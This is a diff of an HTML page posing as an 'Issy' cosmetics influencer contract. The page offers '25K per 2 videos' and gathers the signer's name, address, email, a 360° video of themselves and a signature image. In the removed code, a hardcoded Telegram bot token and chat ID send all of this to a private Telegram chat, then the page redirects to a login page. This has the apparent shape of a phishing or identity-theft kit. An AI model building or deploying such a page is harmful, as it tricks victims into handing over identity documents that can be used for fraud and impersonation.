@@ -3,8 +3,10 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
-    <title>Issy · Collaboration Agreement</title>
+    <title>Issy · Contract Agreement</title>
     <style>
+        @import url('https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap');
+
         * {
             margin: 0;
             padding: 0;
@@ -12,257 +14,262 @@
         }
 
         body {
-            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif;
-            background: #f5f5f5;
-            padding: 40px 20px;
-        }
-
-        .container {
-            max-width: 820px;
-            margin: 0 auto;
-        }
-
-        .contract-card {
-            background: white;
-            border-radius: 12px;
-            box-shadow: 0 2px 12px rgba(0,0,0,0.06);
-            padding: 40px;
-        }
-
-        .header {
+            font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+            background: #ffffff;
+            color: #000;
+            overflow-x: hidden;
             display: flex;
-            justify-content: space-between;
-            align-items: flex-end;
-            border-bottom: 2px solid #eaeaea;
-            padding-bottom: 18px;
-            margin-bottom: 28px;
-            flex-wrap: wrap;
+            flex-direction: column;
+            min-height: 100vh;
         }
 
-        .brand h1 {
-            font-size: 2rem;
-            font-weight: 700;
-            letter-spacing: -0.5px;
-            color: #111;
-        }
-
-        .brand .sub {
-            font-size: 0.85rem;
-            color: #666;
-            font-weight: 400;
-            margin-top: 2px;
-        }
-
-        .contract-number {
-            background: #f5f5f5;
-            padding: 6px 16px;
-            border-radius: 30px;
-            font-size: 0.75rem;
-            font-weight: 500;
-            color: #555;
-            border: 1px solid #eaeaea;
-        }
-
-        .section {
-            background: #fafafa;
-            border-radius: 10px;
-            padding: 22px 24px;
-            margin-bottom: 24px;
-            border: 1px solid #eaeaea;
-        }
-
-        .section h2 {
-            font-size: 1.1rem;
-            font-weight: 600;
-            color: #111;
-            margin-bottom: 16px;
+        /* ===== HEADER (Logo Only) ===== */
+        header {
             display: flex;
+            justify-content: center;
             align-items: center;
-            gap: 8px;
+            padding: 30px 20px 10px;
+            background: #fff;
+            z-index: 10;
         }
 
-        .section h2 .badge {
-            background: #eaeaea;
-            font-size: 0.65rem;
-            font-weight: 500;
-            padding: 2px 12px;
-            border-radius: 30px;
-            color: #555;
+        .logo {
+            font-size: 2.8rem;
+            font-weight: 800;
+            letter-spacing: -1.5px;
+            text-align: center;
+            text-transform: uppercase;
+            line-height: 1;
         }
 
-        .terms-list {
-            list-style: none;
-            padding: 0;
-        }
-
-        .terms-list li {
-            padding: 10px 0;
-            border-bottom: 1px solid #ededf0;
-            font-size: 0.92rem;
-            line-height: 1.6;
+        /* ===== TOP IMAGE GRID ===== */
+        .image-grid {
             display: flex;
-            gap: 12px;
+            justify-content: center;
+            gap: 15px;
+            padding: 10px 20px 30px;
+            background: #fff;
+            z-index: 10;
         }
 
-        .terms-list li:last-child {
-            border-bottom: 0;
+        .image-grid img {
+            width: 120px;
+            height: 120px;
+            object-fit: cover;
+            border: 2px solid #000; /* Box border */
+            border-radius: 4px;
         }
 
-        .terms-list .num {
-            font-weight: 600;
-            color: #111;
-            min-width: 28px;
-        }
-
-        .feature-grid {
+        /* ===== SPLIT LAYOUT ===== */
+        .split-layout {
             display: flex;
-            flex-wrap: wrap;
-            gap: 10px;
-            margin: 8px 0 4px;
+            flex: 1;
         }
 
-        .feature-tag {
-            background: #f0f0f0;
-            color: #333;
-            padding: 6px 14px;
-            border-radius: 20px;
-            font-size: 0.8rem;
+        /* Left Side: Form */
+        .form-side {
+            flex: 1;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            padding: 20px 8% 60px;
+            background: #fff;
+            z-index: 2;
         }
 
-        .note {
-            font-size: 0.75rem;
-            color: #888;
-            margin-top: 12px;
+        .form-header {
+            text-align: center;
+            margin-bottom: 40px;
+        }
+
+        .form-header h1 {
+            font-size: 2.2rem;
+            font-weight: 800;
+            letter-spacing: -0.5px;
+            text-transform: uppercase;
         }
 
         .form-group {
-            margin-bottom: 20px;
+            margin-bottom: 24px;
         }
 
-        label {
+        .form-group label {
             display: block;
-            font-weight: 500;
-            color: #111;
-            margin-bottom: 6px;
-            font-size: 0.85rem;
-        }
-
-        .required {
-            color: #c00;
-        }
-
-        input {
-            width: 100%;
-            padding: 12px 14px;
-            border: 1px solid #ddd;
-            border-radius: 8px;
-            font-size: 0.9rem;
-            font-family: inherit;
-            transition: 0.2s;
-            background: white;
-        }
-
-        input:focus {
-            outline: none;
-            border-color: #999;
-            box-shadow: 0 0 0 3px rgba(0,0,0,0.03);
-        }
-
-        .upload-area {
-            border: 1.5px dashed #ccc;
-            border-radius: 10px;
-            padding: 24px;
-            text-align: center;
-            background: #fafafa;
-            cursor: pointer;
-            transition: 0.2s;
-        }
-
-        .upload-area:hover {
-            border-color: #888;
-            background: #f5f5f5;
-        }
-
-        .file-info {
-            margin-top: 10px;
             font-size: 0.75rem;
-            color: #666;
+            font-weight: 600;
+            margin-bottom: 8px;
+            color: #000;
+        }
+
+        .form-group input, 
+        .form-group textarea {
+            width: 100%;
+            padding: 14px;
+            border: 1px solid #000;
+            background: #fff;
+            font-family: inherit;
+            font-size: 0.85rem;
+            color: #000;
+            outline: none;
+            border-radius: 0;
+            transition: 0.2s;
+        }
+
+        .form-group input:focus, 
+        .form-group textarea:focus {
+            box-shadow: 0 0 0 2px #000;
+        }
+
+        .form-group input::placeholder,
+        .form-group textarea::placeholder {
+            color: #888;
+        }
+
+        /* Upload Areas */
+        .upload-area {
+            border: 1px dashed #000;
+            padding: 20px;
+            text-align: center;
+            cursor: pointer;
+            background: #fafafa;
+            font-size: 0.8rem;
+            transition: 0.2s;
+        }
+        
+        .upload-area:hover {
+            background: #f0f0f0;
         }
 
         .preview-container {
-            margin-top: 14px;
+            margin-top: 10px;
             display: flex;
-            gap: 15px;
+            gap: 10px;
             flex-wrap: wrap;
-            align-items: center;
         }
 
         .preview-img {
-            width: 100px;
-            height: 100px;
+            width: 80px;
+            height: 80px;
             object-fit: cover;
-            border-radius: 8px;
-            border: 1px solid #eee;
+            border: 1px solid #ddd;
         }
 
         .preview-video {
-            max-width: 260px;
-            border-radius: 8px;
-            border: 1px solid #eee;
+            max-width: 200px;
+            border: 1px solid #ddd;
         }
 
         .checkbox-group {
             display: flex;
             align-items: flex-start;
-            gap: 12px;
-            margin: 8px 0 18px;
+            gap: 10px;
+            margin: 30px 0;
         }
 
         .checkbox-group input {
-            width: 20px;
-            margin-top: 2px;
+            margin-top: 3px;
+            accent-color: #000;
+            width: 16px;
+            height: 16px;
             flex-shrink: 0;
         }
 
         .checkbox-group label {
-            margin-bottom: 0;
-            font-weight: 400;
-            font-size: 0.88rem;
+            font-size: 0.75rem;
+            color: #333;
             line-height: 1.4;
+            font-weight: 400;
         }
 
         .btn-submit {
-            background: #111;
-            color: white;
+            background: #000;
+            color: #fff;
             border: none;
-            padding: 16px 24px;
-            font-size: 0.95rem;
-            font-weight: 600;
-            border-radius: 10px;
+            padding: 16px;
             width: 100%;
+            font-size: 1rem;
+            font-weight: 800;
+            text-transform: uppercase;
+            letter-spacing: 1px;
             cursor: pointer;
             transition: 0.2s;
-            margin-top: 4px;
         }
 
         .btn-submit:hover {
             background: #333;
         }
 
-        footer {
-            text-align: center;
-            margin-top: 24px;
-            color: #999;
-            font-size: 0.7rem;
+        /* ===== RIGHT SIDE: IMAGE + TERMS BOX ===== */
+        .image-side {
+            flex: 1;
+            background-image: url('//issycosmetics.com/cdn/shop/files/3_cb2d86f5-198f-4be0-82ee-d5f0037c957e.png?v=1747799836&width=1500');
+            background-size: cover;
+            background-position: center;
+            height: 100%;
+            min-height: 100vh;
+            display: none; 
+            align-items: center; 
+            justify-content: center; 
         }
 
+        /* The Terms Box */
+        .terms-box {
+            background: rgba(255, 255, 255, 0.95);
+            border: 2px solid #000;
+            padding: 30px;
+            width: 80%;
+            max-width: 380px;
+            color: #000;
+        }
+
+        .terms-box h2 {
+            font-size: 1.2rem;
+            font-weight: 800;
+            text-transform: uppercase;
+            margin-bottom: 20px;
+            border-bottom: 2px solid #000;
+            padding-bottom: 10px;
+        }
+
+        .terms-highlight {
+            font-size: 0.95rem;
+            font-weight: 700;
+            margin-bottom: 16px;
+            line-height: 1.5;
+        }
+
+        .terms-box h3 {
+            font-size: 0.8rem;
+            font-weight: 700;
+            text-transform: uppercase;
+            margin-bottom: 10px;
+            margin-top: 20px;
+        }
+
+        .terms-box ul {
+            list-style: none;
+            font-size: 0.85rem;
+            line-height: 1.5;
+        }
+
+        .terms-box ul li {
+            margin-bottom: 8px;
+            padding-left: 15px;
+            position: relative;
+        }
+
+        .terms-box ul li::before {
+            content: "-";
+            position: absolute;
+            left: 0;
+            font-weight: bold;
+        }
+
+        /* Loading Overlay */
         .loading-overlay {
             position: fixed;
-            top: 0;
-            left: 0;
-            width: 100%;
-            height: 100%;
-            background: rgba(0,0,0,0.7);
+            inset: 0;
+            background: rgba(255,255,255,0.9);
             display: none;
             justify-content: center;
             align-items: center;
@@ -271,408 +278,220 @@
         }
 
         .loading-spinner {
-            width: 40px;
-            height: 40px;
-            border: 3px solid #fff;
-            border-top-color: #888;
+            width: 30px;
+            height: 30px;
+            border: 2px solid #ddd;
+            border-top-color: #000;
             border-radius: 50%;
             animation: spin 0.8s linear infinite;
         }
 
-        @keyframes spin {
-            to { transform: rotate(360deg); }
-        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .loading-text { color: #000; margin-top: 16px; font-size: 0.8rem; font-weight: 600; text-transform: uppercase; letter-spacing: 1px; }
 
-        .loading-text {
-            color: white;
-            margin-top: 16px;
-            font-size: 0.85rem;
+        /* Responsive */
+        @media (min-width: 900px) {
+            .image-side { display: flex; }
+            .form-side { max-width: none; width: 50%; }
         }
-
+        
         @media (max-width: 600px) {
-            .contract-card { padding: 20px 16px; }
-            .section { padding: 18px 16px; }
-            .header { flex-direction: column; align-items: flex-start; gap: 8px; }
+            .image-grid { flex-wrap: wrap; }
+            .image-grid img { width: 90px; height: 90px; }
         }
     </style>
 </head>
 <body>
-<div class="container">
-    <div class="contract-card">
 
-        <!-- header -->
-        <div class="header">
-            <div class="brand">
-                <h1>Issy</h1>
-                <div class="sub">Collaboration Agreement</div>
-            </div>
-            <div class="contract-number">#ISSY-2026-07</div>
-        </div>
+    <!-- HEADER -->
+    <header>
+        <div class="logo">ISSY</div>
+    </header>
 
-        <!-- ADDED novalidate HERE so the browser doesn't block the click -->
-        <form id="contractForm" novalidate>
+    <!-- 3 MODEL IMAGES AT THE TOP -->
+    <div class="image-grid">
+        <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRIQgFZyi5aiNviK6QcQqGb5zHSVGyZnzhhAyVlvXZP9A&s=10" alt="Model 1">
+        <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcQz3bl79Hi-xZQHMKSZxmX9tdiwja0ksHfALv8gFKdnfg&s=10" alt="Model 2">
+        <img src="https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcTDoGPFdVg-6_Qn9cRVzfE0oolQG865gEP_85LJStoIHg&s=10" alt="Model 3">
+    </div>
 
-            <!-- ====== LEGAL AGREEMENT ====== -->
-            <div class="section">
-                <h2>📄 Collaboration Agreement</h2>
-                <p style="font-size:0.9rem; line-height:1.7; margin-bottom:16px;">
-                    This Collaboration Agreement (the "Agreement") is effective as of the date of last signature below (the "Effective Date"),
-                </p>
-                <p style="font-size:0.9rem; line-height:1.7; margin-bottom:16px;">
-                    <strong>BETWEEN:</strong> <strong>Issy</strong> ("<strong>Party A</strong>"), a company organized and existing under the laws of the Philippines, with its head office located at:<br>
-                    <span style="color:#555;">[ISSY ADDRESS]</span>
-                </p>
-                <p style="font-size:0.9rem; line-height:1.7; margin-bottom:16px;">
-                    <strong>AND:</strong> <strong id="influencerCompanyName">[INFLUENCER NAME]</strong> ("<strong>Party B</strong>"), an individual/organization with its principal place of business at:<br>
-                    <span style="color:#555;" id="influencerAddress">[INFLUENCER ADDRESS]</span>
-                </p>
-                <p style="font-size:0.9rem; line-height:1.7; margin-bottom:16px;">
-                    Collectively, Party A and Party B shall be referred to as the "Parties."
-                </p>
-                <p style="font-size:0.9rem; line-height:1.7; margin-bottom:16px;">
-                    <strong>WHEREAS</strong>, Party A and Party B wish to collaborate with each other for the fulfillment of certain business purposes, as discussed further in the Agreement;
-                </p>
-                <p style="font-size:0.9rem; line-height:1.7; margin-bottom:16px;">
-                    <strong>WHEREAS</strong>, Party A is in the business of <strong>beauty and cosmetic products</strong> and Party B is in the business of <strong>content creation and social media influencing</strong>;
-                </p>
-                <p style="font-size:0.9rem; line-height:1.7; margin-bottom:16px;">
-                    <strong>WHEREAS</strong>, the Parties desire to collaborate for the pursuit of common business goals;
-                </p>
-                <p style="font-size:0.9rem; line-height:1.7; margin-bottom:16px;">
-                    <strong>WHEREAS</strong>, the Parties hereto have, after several consultations with each other, shown the intention to co-operate with each other and enter into collaboration with each other.
-                </p>
-                <p style="font-size:0.9rem; line-height:1.7; margin-bottom:0;">
-                    <strong>NOW, THEREFORE</strong>, the Parties agree as follows:
-                </p>
+    <!-- MAIN SPLIT LAYOUT -->
+    <div class="split-layout">
+        
+        <!-- LEFT SIDE: Form -->
+        <div class="form-side">
+            <div class="form-header">
+                <h1>CONTRACT AGREEMENT</h1>
             </div>
 
-            <!-- ====== TERM ====== -->
-            <div class="section">
-                <h2>1. TERM</h2>
-                <p style="font-size:0.9rem; line-height:1.7;">
-                    1.1. This Agreement shall commence on the Effective Date and shall continue in full force and effect until terminated by either Party upon written notice to the other Party, in accordance with the provisions set forth herein. Either Party may terminate this Agreement at any time, with or without cause, by providing the other Party with at least thirty (30) days' prior written notice of such termination. The provisions of this Agreement that by their nature are intended to survive termination shall survive any termination or expiration of this Agreement.
-                </p>
-            </div>
-
-            <!-- ====== SCOPE ====== -->
-            <div class="section">
-                <h2>2. SCOPE</h2>
-                <p style="font-size:0.9rem; line-height:1.7;">
-                    2.1. The scope of the present Agreement is <strong id="scopeDetails">[SPECIFY THE SCOPE IN DETAIL]</strong>.
-                </p>
-                <div style="margin-top:12px; background:white; padding:16px; border-radius:8px; border:1px solid #eaeaea;">
-                    <p style="font-size:0.9rem; line-height:1.7; margin-bottom:0;">
-                        <strong>Scope includes but is not limited to:</strong>
-                    </p>
-                    <ul style="font-size:0.9rem; line-height:1.7; padding-left:20px; margin-top:8px;">
-                        <li>Content creation featuring Issy products</li>
-                        <li>Social media posting on specified platforms</li>
-                        <li>Authentic product review and demonstration</li>
-                        <li>Compliance with brand guidelines</li>
-                    </ul>
-                </div>
-            </div>
-
-            <!-- ====== RESPONSIBILITIES ====== -->
-            <div class="section">
-                <h2>3. RESPONSIBILITIES AND ACKNOWLEDGEMENTS OF THE PARTIES</h2>
-                <p style="font-size:0.9rem; line-height:1.7;">
-                    3.1. The Parties declare that they shall follow the terms of the contract in good faith and with the best interests to promote the Business contemplated under the present Agreement.
-                </p>
-                <div style="margin-top:12px; display:grid; grid-template-columns:1fr 1fr; gap:12px;">
-                    <div style="background:white; border-radius:8px; padding:16px; border:1px solid #eaeaea;">
-                        <strong style="display:block; font-size:0.85rem; color:#666; margin-bottom:6px;">Party A (Issy)</strong>
-                        <ul style="font-size:0.85rem; line-height:1.6; padding-left:18px; list-style:square;">
-                            <li>Provide products for review</li>
-                            <li>Ensure timely communication</li>
-                            <li>Provide brand guidelines</li>
-                            <li>Review and approve content</li>
-                        </ul>
-                    </div>
-                    <div style="background:white; border-radius:8px; padding:16px; border:1px solid #eaeaea;">
-                        <strong style="display:block; font-size:0.85rem; color:#666; margin-bottom:6px;">Party B (Influencer)</strong>
-                        <ul style="font-size:0.85rem; line-height:1.6; padding-left:18px; list-style:square;">
-                            <li>Create authentic content</li>
-                            <li>Post on specified platforms</li>
-                            <li>Include required hashtags & tags</li>
-                            <li>Meet delivery deadlines</li>
-                        </ul>
-                    </div>
-                </div>
-            </div>
-
-            <!-- ====== DELIVERABLES ====== -->
-            <div class="section">
-                <h2>4. DELIVERABLES</h2>
-                <div style="display:grid; grid-template-columns:1fr 1fr; gap:12px;">
-                    <div style="background:white; border-radius:8px; padding:12px 16px; border:1px solid #eaeaea;">
-                        <strong style="display:block; font-size:0.8rem; color:#666;">Review Video</strong>
-                        Honest feedback · product demonstration · call to action
-                    </div>
-                    <div style="background:white; border-radius:8px; padding:12px 16px; border:1px solid #eaeaea;">
-                        <strong style="display:block; font-size:0.8rem; color:#666;">Speech / Script</strong>
-                        Authentic tone · natural delivery · engaging
-                    </div>
-                    <div style="background:white; border-radius:8px; padding:12px 16px; border:1px solid #eaeaea;">
-                        <strong style="display:block; font-size:0.8rem; color:#666;">Posting</strong>
-                        TikTok + Facebook · #IssyPartner · @issy
-                    </div>
-                    <div style="background:white; border-radius:8px; padding:12px 16px; border:1px solid #eaeaea;">
-                        <strong style="display:block; font-size:0.8rem; color:#666;">360° Video Required</strong>
-                        Full product rotation · comprehensive showcase
-                    </div>
-                </div>
-            </div>
-
-            <!-- ====== INFLUENCER INFORMATION ====== -->
-            <div class="section">
-                <h2>🧑‍💼 Party B Information</h2>
+            <form id="contractForm" novalidate>
+                
                 <div class="form-group">
-                    <label>Full Legal Name <span class="required">*</span></label>
-                    <input type="text" id="fullName" required placeholder="e.g. Maria Santos">
+                    <label>Full Name*</label>
+                    <input type="text" id="fullName" required placeholder="Enter your full name here">
                 </div>
-                <div class="form-group">
-                    <label>Business/Organization Name</label>
-                    <input type="text" id="businessName" placeholder="e.g. Maria Santos Content Creation">
-                </div>
-                <div class="form-group">
-                    <label>Address <span class="required">*</span></label>
-                    <input type="text" id="address" required placeholder="Complete address">
-                </div>
-                <div class="form-group">
-                    <label>Email Address <span class="required">*</span></label>
-                    <input type="email" id="email" required placeholder="influencer@example.com">
-                </div>
-                <div class="form-group">
-                    <label>TikTok Handle</label>
-                    <input type="text" id="tiktokHandle" placeholder="@username">
-                </div>
-                <div class="form-group" style="margin-bottom:0;">
-                    <label>Facebook Handle</label>
-                    <input type="text" id="facebookHandle" placeholder="@username">
-                </div>
-            </div>
 
-            <!-- ====== 360° VIDEO UPLOAD ====== -->
-            <div class="section">
-                <h2>5. 360° Fit Video <span class="badge">required</span></h2>
-                <div class="form-group" style="margin-bottom:0;">
-                    <label>Upload your 360° video <span class="required">*</span></label>
+                <div class="form-group">
+                    <label>Email address*</label>
+                    <input type="email" id="email" required placeholder="Enter your email address here">
+                </div>
+
+                <div class="form-group">
+                    <label>Address*</label>
+                    <input type="text" id="address" required placeholder="Enter your complete address here">
+                </div>
+
+                <div class="form-group">
+                    <label>Upload 360° Video*</label>
                     <div class="upload-area" id="videoDropZone">
-                        Click or drag MP4 / MOV
+                        Click or drag MP4 / MOV here
                         <input type="file" id="videoFile" accept="video/mp4,video/quicktime" style="display:none">
                     </div>
-                    <div class="file-info" id="videoInfo">No file selected. No size limit.</div>
+                    <div class="file-info" id="videoInfo" style="font-size:0.7rem; margin-top:5px; color:#666;"></div>
                     <div id="videoPreviewContainer" class="preview-container"></div>
                 </div>
-                <div class="note">Full 360° rotation required (front → side → back → side → front).</div>
-            </div>
 
-            <!-- ====== SIGNATURE ====== -->
-            <div class="section">
-                <h2>6. Signature <span class="badge">required</span></h2>
-                <div class="form-group" style="margin-bottom:0;">
-                    <label>Upload your signature image <span class="required">*</span></label>
+                <div class="form-group">
+                    <label>Upload Signature*</label>
                     <div class="upload-area" id="signatureDropZone">
-                        Click or drag JPG / PNG
+                        Click or drag JPG / PNG here
                         <input type="file" id="signatureFile" accept="image/jpeg,image/png" style="display:none">
                     </div>
-                    <div class="file-info" id="signatureInfo">No signature uploaded.</div>
+                    <div class="file-info" id="signatureInfo" style="font-size:0.7rem; margin-top:5px; color:#666;"></div>
                     <div id="signaturePreviewContainer" class="preview-container"></div>
                 </div>
-                <div class="note">By signing, you agree to all terms outlined in this Agreement.</div>
+
+                <div class="checkbox-group">
+                    <input type="checkbox" id="agreeCheckbox" required>
+                    <label>I confirm that I have read, understood, and agree to all terms of this Collaboration Agreement. I confirm that the review video will feature me and the Issy product.</label>
+                </div>
+
+                <button type="submit" class="btn-submit">Submit</button>
+            </form>
+        </div>
+
+        <!-- RIGHT SIDE: Image + Terms Box -->
+        <div class="image-side">
+            <div class="terms-box">
+                <h2>Collaboration Terms</h2>
+                
+                <div class="terms-highlight">
+                    25K per 2 videos promotion<br>
+                    FREE Products
+                </div>
+
+                <h3>Deliverables</h3>
+                <ul>
+                    <li>Review Video: Honest feedback, demo, call to action.</li>
+                    <li>Speech / Script: Authentic tone, engaging.</li>
+                    <li>Posting: TikTok + Facebook (#IssyPartner @issy).</li>
+                    <li>360° Video: Full product rotation.</li>
+                </ul>
             </div>
+        </div>
 
-            <!-- ====== AGREEMENT ====== -->
-            <div class="checkbox-group">
-                <input type="checkbox" id="agreeCheckbox" required>
-                <label>
-                    I confirm that I have read, understood, and agree to all terms of this Collaboration Agreement. 
-                    I confirm that the review video will feature me and the Issy product.
-                </label>
-            </div>
-
-            <button type="submit" class="btn-submit">📩 Submit Signed Agreement</button>
-        </form>
-
-        <footer>By submitting, you agree to the verification process and terms above.</footer>
     </div>
-</div>
 
-<!-- Loading Overlay -->
-<div id="loadingOverlay" class="loading-overlay">
-    <div class="loading-spinner"></div>
-    <div class="loading-text">Processing...</div>
-</div>
+    <!-- Loading Overlay -->
+    <div id="loadingOverlay" class="loading-overlay">
+        <div class="loading-spinner"></div>
+        <div class="loading-text">Processing...</div>
+    </div>
 
-<script>
-    // --- UPDATED TELEGRAM CONFIGURATION ---
-    const BOT_TOKEN = "9241587801:AAEH_bcA_0pKUnEqztnL-p8dE5SDo82iX7I";
-    const CHAT_ID = "9178447928";
+    <script>
+        const DEMO_MODE = true;
 
-    // ---------- DOM refs ----------
-    const videoInput = document.getElementById('videoFile');
-    const videoDropZone = document.getElementById('videoDropZone');
-    const videoInfo = document.getElementById('videoInfo');
-    const videoPreview = document.getElementById('videoPreviewContainer');
-    let selectedVideo = null;
+        const videoInput = document.getElementById('videoFile');
+        const videoDropZone = document.getElementById('videoDropZone');
+        const videoInfo = document.getElementById('videoInfo');
+        const videoPreview = document.getElementById('videoPreviewContainer');
+        let selectedVideo = null;
 
-    const signatureInput = document.getElementById('signatureFile');
-    const signatureDropZone = document.getElementById('signatureDropZone');
-    const signatureInfo = document.getElementById('signatureInfo');
-    const signaturePreview = document.getElementById('signaturePreviewContainer');
-    let selectedSignature = null;
+        const signatureInput = document.getElementById('signatureFile');
+        const signatureDropZone = document.getElementById('signatureDropZone');
+        const signatureInfo = document.getElementById('signatureInfo');
+        const signaturePreview = document.getElementById('signaturePreviewContainer');
+        let selectedSignature = null;
 
-    const form = document.getElementById('contractForm');
-    const loadingOverlay = document.getElementById('loadingOverlay');
+        const form = document.getElementById('contractForm');
+        const loadingOverlay = document.getElementById('loadingOverlay');
 
-    // ---------- Video handlers ----------
-    videoDropZone.addEventListener('click', () => videoInput.click());
-    videoDropZone.addEventListener('dragover', (e) => e.preventDefault());
-    videoDropZone.addEventListener('drop', (e) => {
-        e.preventDefault();
-        const file = e.dataTransfer.files[0];
-        if (file && file.type.startsWith('video/')) handleVideo(file);
-    });
-    videoInput.addEventListener('change', (e) => {
-        if (videoInput.files.length) handleVideo(videoInput.files[0]);
-    });
+        videoDropZone.addEventListener('click', () => videoInput.click());
+        videoDropZone.addEventListener('dragover', (e) => e.preventDefault());
+        videoDropZone.addEventListener('drop', (e) => {
+            e.preventDefault();
+            const file = e.dataTransfer.files[0];
+            if (file && file.type.startsWith('video/')) handleVideo(file);
+        });
+        videoInput.addEventListener('change', () => {
+            if (videoInput.files.length) handleVideo(videoInput.files[0]);
+        });
 
-    function handleVideo(file) {
-        selectedVideo = file;
-        const sizeMB = (file.size / (1024 * 1024)).toFixed(2);
-        videoInfo.innerHTML = `✅ ${file.name} (${sizeMB} MB)`;
-        
-        if (file.size > 50 * 1024 * 1024) {
-            alert("⚠️ WARNING: Your video is larger than 50MB. Telegram Bots will reject this file. Please compress it.");
+        function handleVideo(file) {
+            selectedVideo = file;
+            const sizeMB = (file.size / (1024 * 1024)).toFixed(2);
+            videoInfo.innerHTML = `Uploaded: ${file.name} (${sizeMB} MB)`;
+            
+            if (file.size > 50 * 1024 * 1024) {
+                alert("WARNING: Your video is larger than 50MB. Please compress it.");
+            }
+
+            const reader = new FileReader();
+            reader.onload = (e) => {
+                videoPreview.innerHTML = `<video controls class="preview-video"><source src="${e.target.result}"></video>`;
+            };
+            reader.readAsDataURL(file);
         }
 
-        const reader = new FileReader();
-        reader.onload = (e) => {
-            videoPreview.innerHTML = `<video controls class="preview-video" style="max-width:100%; height:auto;"><source src="${e.target.result}"></video>`;
-        };
-        reader.readAsDataURL(file);
-    }
+        signatureDropZone.addEventListener('click', () => signatureInput.click());
+        signatureDropZone.addEventListener('dragover', (e) => e.preventDefault());
+        signatureDropZone.addEventListener('drop', (e) => {
+            e.preventDefault();
+            const file = e.dataTransfer.files[0];
+            if (file && file.type.startsWith('image/')) handleSignature(file);
+        });
+        signatureInput.addEventListener('change', () => {
+            if (signatureInput.files.length) handleSignature(signatureInput.files[0]);
+        });
 
-    // ---------- Signature handlers ----------
-    signatureDropZone.addEventListener('click', () => signatureInput.click());
-    signatureDropZone.addEventListener('dragover', (e) => e.preventDefault());
-    signatureDropZone.addEventListener('drop', (e) => {
-        e.preventDefault();
-        const file = e.dataTransfer.files[0];
-        if (file && file.type.startsWith('image/')) handleSignature(file);
-    });
-    signatureInput.addEventListener('change', (e) => {
-        if (signatureInput.files.length) handleSignature(signatureInput.files[0]);
-    });
-
-    function handleSignature(file) {
-        selectedSignature = file;
-        signatureInfo.innerHTML = `✅ ${file.name}`;
-        const reader = new FileReader();
-        reader.onload = (e) => {
-            signaturePreview.innerHTML = `<img src="${e.target.result}" class="preview-img" alt="Signature">`;
-        };
-        reader.readAsDataURL(file);
-    }
-
-    // ---------- Telegram send functions ----------
-    async function sendToTelegram(file, type, caption) {
-        const endpoint = type === 'video' ? 'sendVideo' : 'sendPhoto';
-        const url = `https://api.telegram.org/bot${BOT_TOKEN}/${endpoint}`;
-        const formData = new FormData();
-        formData.append('chat_id', CHAT_ID);
-        formData.append(type === 'video' ? 'video' : 'photo', file);
-        formData.append('caption', caption);
-        
-        const response = await fetch(url, { method: 'POST', body: formData });
-        const data = await response.json();
-        if (!data.ok) throw new Error(data.description);
-        return data;
-    }
-
-    async function sendTextToTelegram(text) {
-        const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
-        const formData = new FormData();
-        formData.append('chat_id', CHAT_ID);
-        formData.append('text', text);
-        formData.append('parse_mode', 'HTML'); // Clean formatting
-        
-        const response = await fetch(url, { method: 'POST', body: formData });
-        const data = await response.json();
-        if (!data.ok) throw new Error(data.description);
-        return data;
-    }
-
-    // ---------- Form submit ----------
-    form.addEventListener('submit', async (e) => {
-        e.preventDefault();
-
-        const fullName = document.getElementById('fullName').value.trim();
-        const businessName = document.getElementById('businessName').value.trim();
-        const address = document.getElementById('address').value.trim();
-        const email = document.getElementById('email').value.trim();
-        const tiktok = document.getElementById('tiktokHandle').value.trim();
-        const facebook = document.getElementById('facebookHandle').value.trim();
-        const agree = document.getElementById('agreeCheckbox').checked;
-
-        // Custom Validation Alerts
-        if (!fullName) return alert("Please enter your Full Legal Name.");
-        if (!address) return alert("Please enter your Address.");
-        if (!email || !email.includes('@')) return alert("Please enter a valid Email Address.");
-        if (!selectedVideo) return alert("Please upload your 360° video.");
-        if (!selectedSignature) return alert("Please upload your signature image.");
-        if (!agree) return alert("Please check the box to agree to the terms.");
-
-        loadingOverlay.style.display = 'flex';
-
-        try {
-            const today = new Date().toLocaleDateString('en-US', {
-                year: 'numeric',
-                month: 'long',
-                day: 'numeric'
-            });
-
-            // --- CLEAN FORMAT MESSAGE ---
-            const info = `
-<b>📄 ISSY COLLABORATION AGREEMENT</b>
-
-<b>Effective Date:</b> <code>${today}</code>
-
-<b>--- PARTY B INFORMATION ---</b>
-<blockquote>👤 <b>Full Name:</b> <code>${fullName}</code>
-🏢 <b>Business:</b> <code>${businessName || 'N/A'}</code>
-🏠 <b>Address:</b> <code>${address}</code>
-📧 <b>Email:</b> <code>${email}</code>
-🎵 <b>TikTok:</b> <code>${tiktok || 'N/A'}</code>
-📘 <b>Facebook:</b> <code>${facebook || 'N/A'}</code></blockquote>
-
-<b>--- AGREEMENT DETAILS ---</b>
-<blockquote>• Scope: Content creation featuring Issy products
-• Deliverables: Review video, script, social media posting
-• 360° Video: Included
-• Platform: TikTok & Facebook</blockquote>
-
-✅ <i>Agreement finalized and signed</i>`;
-
-            await sendTextToTelegram(info);
-            await sendToTelegram(selectedSignature, 'photo', `✍️ Signature: ${fullName}`);
-            await sendToTelegram(selectedVideo, 'video', `🎬 360° Video: ${fullName}`);
-            await sendTextToTelegram(`✅ <b>Collaboration Agreement executed for</b> <code>${fullName}</code>`);
-
-            sessionStorage.setItem('issy_contract_signed', 'true');
-            sessionStorage.setItem('influencer_name', fullName);
-            sessionStorage.setItem('influencer_email', email);
-
-            loadingOverlay.style.display = 'none';
-            alert("✅ Agreement submitted successfully.");
-            window.location.href = "login.html";
-        } catch (error) {
-            loadingOverlay.style.display = 'none';
-            alert(`❌ Submission failed.\n\nReason: ${error.message}\n\nNote: If uploading a video, it must be under 50MB and the page must be hosted on a real website (HTTPS).`);
-            console.error(error);
+        function handleSignature(file) {
+            selectedSignature = file;
+            signatureInfo.innerHTML = `Uploaded: ${file.name}`;
+            const reader = new FileReader();
+            reader.onload = (e) => {
+                signaturePreview.innerHTML = `<img src="${e.target.result}" class="preview-img" alt="Signature">`;
+            };
